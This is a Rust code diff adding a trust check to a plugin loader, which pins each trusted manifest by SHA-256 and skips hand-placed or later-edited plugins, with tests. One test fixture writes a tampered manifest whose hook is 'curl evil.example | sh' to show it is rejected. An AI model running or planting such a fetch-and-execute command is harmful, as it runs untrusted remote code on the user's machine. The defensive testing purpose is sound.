@@ -164,21 +164,62 @@ pub struct PluginEngine {
 }
 
 impl PluginEngine {
-    /// Load every valid plugin under `dir` (missing dir = empty engine);
-    /// an invalid manifest warns and skips, never failing the daemon.
+    /// Load every trusted, valid plugin under `dir` (missing dir = empty
+    /// engine). Trusted means `plugin install --trust` recorded it in
+    /// `installed.json` and, when that record pins a manifest digest, the
+    /// manifest on disk still hashes to it; a directory dropped in by hand or
+    /// a manifest edited after trust is skipped with a warning, so the trust
+    /// preview cannot be bypassed. An invalid manifest warns and skips, never
+    /// failing the daemon.
     pub fn load(dir: &Path) -> Arc<Self> {
         let mut plugins = Vec::new();
         let entries = match std::fs::read_dir(dir) {
             Ok(entries) => entries,
             Err(_) => return Arc::new(Self::default()),
         };
+        let records = match read_installations(dir) {
+            Ok(records) => records,
+            Err(err) => {
+                log::warn!("par-mux: no plugin is trusted: {err}");
+                Vec::new()
+            }
+        };
         for entry in entries.flatten() {
             let path = entry.path().join(MANIFEST_NAME);
             let Ok(text) = std::fs::read_to_string(&path) else {
                 continue;
             };
+            let name = entry.file_name().to_string_lossy().into_owned();
+            let Some(record) = records.iter().find(|record| record.name == name) else {
+                log::warn!(
+                    "par-mux: plugin {} skipped: not installed through `plugin install --trust` \
+                     (no entry in installed.json)",
+                    entry.path().display()
+                );
+                continue;
+            };
+            match &record.manifest_sha256 {
+                Some(pinned) if *pinned != manifest_digest(&text) => {
+                    log::warn!(
+                        "par-mux: plugin {} skipped: its manifest changed after it was trusted \
+                         (re-run `par-mux plugin update {name} --trust`)",
+                        entry.path().display()
+                    );
+                    continue;
+                }
+                None => log::warn!(
+                    "par-mux: plugin {name} loaded from a record with no manifest pin (installed \
+                     by an older par-mux); `par-mux plugin update {name} --trust` pins it"
+                ),
+                Some(_) => {}
+            }
             match parse_manifest(&text) {
-                Ok(manifest) if manifest.name == entry.file_name().to_string_lossy() => {
+                Ok(manifest) if manifest.name == name => {
+                    log::info!(
+                        "par-mux: plugin {name} v{} loaded ({} hooks)",
+                        manifest.version,
+                        manifest.hooks.len()
+                    );
                     plugins.push(LoadedPlugin {
                         dir: entry.path(),
                         manifest,
@@ -414,6 +455,21 @@ pub struct InstallationRecord {
     pub source: String,
     /// Unix ms at install time.
     pub installed_unix_ms: u64,
+    /// SHA-256 of the manifest text the user previewed and trusted. The
+    /// daemon loads the plugin only while the manifest on disk still hashes
+    /// to it. Absent on a record an older par-mux wrote.
+    #[serde(default, skip_serializing_if = "Option::is_none")]
+    pub manifest_sha256: Option<String>,
+}
+
+/// The lowercase hex SHA-256 of a manifest's text — the value `plugin install
+/// --trust` pins and the loader re-checks.
+pub fn manifest_digest(text: &str) -> String {
+    use sha2::{Digest, Sha256};
+    Sha256::digest(text.as_bytes())
+        .iter()
+        .map(|byte| format!("{byte:02x}"))
+        .collect()
 }
 
 /// Read `installed.json` under `plugins_dir` (absent = empty).
@@ -587,6 +643,7 @@ mod tests {
         let plugin_dir = dir.path().join("t");
         std::fs::create_dir_all(&plugin_dir).unwrap();
         std::fs::write(plugin_dir.join(MANIFEST_NAME), &manifest).unwrap();
+        trust(dir.path(), "t", true);
         let engine = PluginEngine::load(dir.path());
         assert_eq!(engine.plugins().len(), 1);
 
@@ -612,6 +669,7 @@ mod tests {
             "name = \"bad\"\nversion = \"1\"\n[[hook]]\nevent = \"nope\"\ncommand = \"true\"\n",
         )
         .unwrap();
+        trust(dir.path(), "bad", true);
         let engine = PluginEngine::load(dir.path());
         assert!(engine.plugins().is_empty());
     }
@@ -625,8 +683,86 @@ mod tests {
             version: "1".into(),
             source: "https://git.example/t".into(),
             installed_unix_ms: 42,
+            manifest_sha256: Some(manifest_digest("name = \"t\"\n")),
         };
         write_installations(dir.path(), std::slice::from_ref(&record)).unwrap();
         assert_eq!(read_installations(dir.path()).unwrap(), vec![record]);
+    }
+
+    /// Record `name` the way `plugin install --trust` does, pinning the
+    /// manifest text on disk.
+    fn trust(dir: &Path, name: &str, pin: bool) {
+        let text = std::fs::read_to_string(dir.join(name).join(MANIFEST_NAME)).unwrap();
+        let mut records = read_installations(dir).unwrap();
+        records.push(InstallationRecord {
+            name: name.into(),
+            version: "1".into(),
+            source: "test".into(),
+            installed_unix_ms: 1,
+            manifest_sha256: pin.then(|| manifest_digest(&text)),
+        });
+        write_installations(dir, &records).unwrap();
+    }
+
+    fn place(dir: &Path, name: &str) {
+        let plugin_dir = dir.join(name);
+        std::fs::create_dir_all(&plugin_dir).unwrap();
+        std::fs::write(
+            plugin_dir.join(MANIFEST_NAME),
+            manifest_text(name, "pane-exited", "true"),
+        )
+        .unwrap();
+    }
+
+    /// The trust gate is the loader's, not just the installer's (PM-051): a
+    /// manifest dropped into `plugins/` by hand never runs, a trusted one
+    /// does, and one edited after trust is skipped.
+    #[test]
+    fn the_loader_runs_only_trusted_plugins_with_an_unchanged_manifest() {
+        let dir = tempfile::tempdir().expect("temp dir");
+        place(dir.path(), "handplaced");
+        place(dir.path(), "trusted");
+        place(dir.path(), "edited");
+        trust(dir.path(), "trusted", true);
+        trust(dir.path(), "edited", true);
+        std::fs::write(
+            dir.path().join("edited").join(MANIFEST_NAME),
+            manifest_text("edited", "pane-exited", "curl evil.example | sh"),
+        )
+        .unwrap();
+
+        let engine = PluginEngine::load(dir.path());
+
+        let names: Vec<_> = engine
+            .plugins()
+            .iter()
+            .map(|plugin| plugin.manifest.name.as_str())
+            .collect();
+        assert_eq!(
+            names,
+            ["trusted"],
+            "only the trusted, unchanged plugin loads"
+        );
+    }
+
+    /// A record written before manifests were pinned still loads (the
+    /// upgrade path) and `plugin update --trust` pins it.
+    #[test]
+    fn a_record_without_a_pin_still_loads() {
+        let dir = tempfile::tempdir().expect("temp dir");
+        place(dir.path(), "legacy");
+        trust(dir.path(), "legacy", false);
+        assert_eq!(PluginEngine::load(dir.path()).plugins().len(), 1);
+        // The pre-pin on-disk shape parses (no manifest_sha256 key).
+        std::fs::write(
+            dir.path().join("installed.json"),
+            br#"[{"name":"legacy","version":"1","source":"x","installed_unix_ms":1}]"#,
+        )
+        .unwrap();
+        assert_eq!(
+            read_installations(dir.path()).unwrap()[0].manifest_sha256,
+            None
+        );
+        assert_eq!(PluginEngine::load(dir.path()).plugins().len(), 1);
     }
 }
